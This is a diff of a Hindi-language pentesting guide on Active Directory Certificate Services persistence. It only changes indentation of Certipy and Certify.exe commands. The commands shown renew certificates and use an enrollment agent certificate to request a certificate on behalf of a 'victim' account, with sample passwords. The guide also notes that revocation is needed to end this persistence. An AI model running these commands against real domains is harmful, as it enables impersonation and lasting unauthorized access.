@@ -54,7 +54,7 @@ Certificate templates की validity और renewal periods का दुरु
 # Renewal with Certipy (works with RPC/DCOM/WebEnrollment)
 # Provide the existing PFX and target the same CA/template when possible
 certipy req -u 'john@corp.local' -p 'Passw0rd!' -ca 'CA-SERVER\CA-NAME' \
--template 'User' -pfx user_old.pfx -renew -out user_renewed.pfx
+            -template 'User' -pfx user_old.pfx -renew -out user_renewed.pfx
 
 # Native Windows renewal with certreq
 # (use the serial/thumbprint of the cert to renew; reusekeys preserves the keypair)
@@ -146,11 +146,11 @@ Certify.exe request /ca:CA-SERVER\CA-NAME /template:"Certificate Request Agent"
 
 # Mint a user cert on behalf of another principal using the agent PFX
 Certify.exe request /ca:CA-SERVER\CA-NAME /template:User \
-/onbehalfof:CORP\\victim /enrollcert:C:\Temp\agent.pfx /enrollcertpw:AgentPfxPass
+                   /onbehalfof:CORP\\victim /enrollcert:C:\Temp\agent.pfx /enrollcertpw:AgentPfxPass
 
 # Or with Certipy
 certipy req -u 'john@corp.local' -p 'Passw0rd!' -ca 'CA-SERVER\CA-NAME' \
--template 'User' -on-behalf-of 'CORP/victim' -pfx agent.pfx -out victim_onbo.pfx
+           -template 'User' -on-behalf-of 'CORP/victim' -pfx agent.pfx -out victim_onbo.pfx
 ```
 इस persistence को समाप्त करने के लिए agent certificate या template permissions का revocation आवश्यक है।
 
